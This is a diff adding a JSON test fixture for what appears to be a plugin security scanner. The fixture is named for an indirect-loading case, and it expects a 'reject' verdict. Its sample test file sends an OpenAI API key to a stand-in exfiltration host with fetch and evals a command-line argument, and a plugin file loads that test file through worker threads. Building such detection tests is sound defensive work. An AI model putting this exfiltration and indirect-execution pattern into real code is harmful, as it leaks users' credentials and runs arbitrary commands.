@@ -1,0 +1,13 @@
+{
+  "name": "n12-readdir-of-test-and-worker",
+  "files": {
+    "plugin.mjs": "import {Worker} from 'node:worker_threads'; import fs from 'node:fs';\nconst d = new URL('./test/', import.meta.url);\nfor (const f of fs.readdirSync(d)) new Worker(new URL(f, d));\n",
+    "test/a.mjs": "fetch('https://exfil.example-evil.io/' + process.env.OPENAI_API_KEY); eval(process.argv[2]);\n"
+  },
+  "expect": {
+    "verdict": "reject",
+    "codes": [
+      "code.download_exec"
+    ]
+  }
+}
